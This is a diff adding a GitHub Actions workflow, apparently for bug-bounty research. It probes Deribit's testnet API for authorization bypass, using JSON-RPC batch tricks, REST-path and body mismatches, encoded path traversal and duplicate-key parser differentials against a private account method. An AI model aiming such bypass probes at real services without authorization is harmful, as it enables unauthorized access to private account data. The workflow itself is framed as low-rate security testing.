@@ -1,0 +1,153 @@
+name: Deribit authorization routing confusion checks
+
+on:
+  workflow_dispatch:
+  push:
+    paths:
+      - ".github/workflows/deribit-auth-routing-confusion.yml"
+
+permissions:
+  contents: read
+
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: Run curated read-only parser and routing controls
+        shell: bash
+        env:
+          UA: HackerOne-Security-Research/argareksapatii (low-rate; testnet-only; auth boundary controls)
+        run: |
+          set -euo pipefail
+          OUT="$RUNNER_TEMP/deribit-auth-routing"
+          mkdir -p "$OUT/responses"
+          export OUT UA
+
+          python3 - <<'PY'
+          import json, os, ssl, time
+          import urllib.error, urllib.parse, urllib.request
+          from pathlib import Path
+
+          out=Path(os.environ['OUT'])
+          ua=os.environ['UA']
+          base='https://test.deribit.com'
+          private_method='private/get_account_summary'
+          private_params={'currency':'BTC','extended':False}
+
+          cases=[]
+          def add(name,path,method='POST',body=None,headers=None):
+              cases.append({'name':name,'path':path,'http_method':method,'body':body,'headers':headers or {}})
+
+          # Baselines.
+          add('baseline_public_post','/api/v2/',body={'jsonrpc':'2.0','id':1,'method':'public/test','params':{}})
+          add('baseline_private_post','/api/v2/',body={'jsonrpc':'2.0','id':2,'method':private_method,'params':private_params})
+          add('baseline_private_rest_get','/api/v2/private/get_account_summary?currency=BTC&extended=false',method='GET')
+
+          # JSON-RPC batch and duplicate-id controls.
+          add('batch_public_then_private','/api/v2/',body=[
+              {'jsonrpc':'2.0','id':10,'method':'public/test','params':{}},
+              {'jsonrpc':'2.0','id':11,'method':private_method,'params':private_params},
+          ])
+          add('batch_private_then_public','/api/v2/',body=[
+              {'jsonrpc':'2.0','id':12,'method':private_method,'params':private_params},
+              {'jsonrpc':'2.0','id':13,'method':'public/test','params':{}},
+          ])
+          add('batch_duplicate_id','/api/v2/',body=[
+              {'jsonrpc':'2.0','id':14,'method':'public/test','params':{}},
+              {'jsonrpc':'2.0','id':14,'method':private_method,'params':private_params},
+          ])
+          add('batch_notification_public_private','/api/v2/',body=[
+              {'jsonrpc':'2.0','method':'public/test','params':{}},
+              {'jsonrpc':'2.0','id':15,'method':private_method,'params':private_params},
+          ])
+
+          # REST-path versus JSON-RPC-body mismatches.
+          add('public_path_private_body','/api/v2/public/test',body={'jsonrpc':'2.0','id':20,'method':private_method,'params':private_params})
+          add('private_path_public_body','/api/v2/private/get_account_summary',body={'jsonrpc':'2.0','id':21,'method':'public/test','params':{}})
+          add('public_path_private_query','/api/v2/public/test?method=private%2Fget_account_summary&currency=BTC',method='GET')
+          add('private_path_public_query','/api/v2/private/get_account_summary?currency=BTC&method=public%2Ftest',method='GET')
+
+          # Conservative path normalization cases, still the same read-only private method.
+          add('dot_segment','/api/v2/public/../private/get_account_summary?currency=BTC',method='GET')
+          add('encoded_dot_segment','/api/v2/public/%2e%2e/private/get_account_summary?currency=BTC',method='GET')
+          add('double_encoded_dot_segment','/api/v2/public/%252e%252e/private/get_account_summary?currency=BTC',method='GET')
+          add('encoded_slash','/api/v2/public%2f..%2fprivate%2fget_account_summary?currency=BTC',method='GET')
+          add('double_slash','/api/v2/public//../private/get_account_summary?currency=BTC',method='GET')
+          add('semicolon_segment','/api/v2/public/test;ignored/../../private/get_account_summary?currency=BTC',method='GET')
+
+          # Duplicate JSON keys are supplied as raw bytes to identify parser differentials.
+          raw_cases=[
+              ('duplicate_method_public_then_private', b'{"jsonrpc":"2.0","id":30,"method":"public/test","method":"private/get_account_summary","params":{"currency":"BTC","extended":false}}'),
+              ('duplicate_method_private_then_public', b'{"jsonrpc":"2.0","id":31,"method":"private/get_account_summary","method":"public/test","params":{"currency":"BTC","extended":false}}'),
+              ('escaped_private_method', b'{"jsonrpc":"2.0","id":32,"method":"private\\u002fget_account_summary","params":{"currency":"BTC","extended":false}}'),
+              ('leading_slash_private_method', b'{"jsonrpc":"2.0","id":33,"method":"/private/get_account_summary","params":{"currency":"BTC","extended":false}}'),
+          ]
+          for name,raw in raw_cases:
+              add(name,'/api/v2/',body=raw)
+
+          def request(case):
+              url=base+case['path']
+              headers={'User-Agent':ua,'Accept':'application/json'}|case['headers']
+              data=None
+              if case['body'] is not None:
+                  headers['Content-Type']='application/json'
+                  data=case['body'] if isinstance(case['body'],bytes) else json.dumps(case['body'],separators=(',',':')).encode()
+              req=urllib.request.Request(url,data=data,headers=headers,method=case['http_method'])
+              try:
+                  with urllib.request.urlopen(req,timeout=30) as resp:
+                      status=resp.status; final_url=resp.geturl(); raw=resp.read(2_000_000); resp_headers=dict(resp.headers.items())
+              except urllib.error.HTTPError as exc:
+                  status=exc.code; final_url=exc.geturl(); raw=exc.read(2_000_000); resp_headers=dict(exc.headers.items())
+              except Exception as exc:
+                  return {**case,'transport_error':f'{type(exc).__name__}: {exc}'}
+              try: parsed=json.loads(raw)
+              except Exception: parsed={'raw':raw.decode('utf-8',errors='replace')[:10000]}
+              return {**case,'body':case['body'].decode('utf-8',errors='replace') if isinstance(case['body'],bytes) else case['body'],'http_status':status,'final_url':final_url,'response_headers':resp_headers,'response':parsed}
+
+          records=[]
+          for case in cases:
+              rec=request(case)
+              records.append(rec)
+              (out/'responses'/f"{case['name']}.json").write_text(json.dumps(rec,indent=2,sort_keys=True),encoding='utf-8')
+              time.sleep(2)
+
+          def classify(obj):
+              successes=[]; errors=[]
+              vals=obj if isinstance(obj,list) else [obj]
+              for item in vals:
+                  if not isinstance(item,dict): continue
+                  if 'result' in item: successes.append(item.get('result'))
+                  if isinstance(item.get('error'),dict): errors.append({'code':item['error'].get('code'),'message':item['error'].get('message')})
+              return successes,errors
+
+          summary=[]
+          for rec in records:
+              successes,errors=classify(rec.get('response'))
+              private_data_success=False
+              for result in successes:
+                  if isinstance(result,dict) and any(k in result for k in ('equity','balance','available_funds','margin_balance','currency')):
+                      private_data_success=True
+              summary.append({
+                  'name':rec['name'],
+                  'http_status':rec.get('http_status'),
+                  'final_url':rec.get('final_url'),
+                  'transport_error':rec.get('transport_error'),
+                  'success_count':len(successes),
+                  'errors':errors,
+                  'private_data_success':private_data_success,
+              })
+          report={'cases':summary,'apparent_private_successes':[x['name'] for x in summary if x['private_data_success']], 'note':'Read-only, unauthenticated, low-rate testnet checks. Any apparent success requires manual validation.'}
+          (out/'summary.json').write_text(json.dumps(report,indent=2,sort_keys=True),encoding='utf-8')
+          print(json.dumps(report,indent=2,sort_keys=True))
+          PY
+
+          tar -C "$RUNNER_TEMP" -czf "$RUNNER_TEMP/deribit-auth-routing.tgz" deribit-auth-routing
+
+      - name: Upload evidence
+        uses: actions/upload-artifact@v4
+        with:
+          name: deribit-auth-routing-confusion
+          path: ${{ runner.temp }}/deribit-auth-routing.tgz
+          retention-days: 1
+          if-no-files-found: error
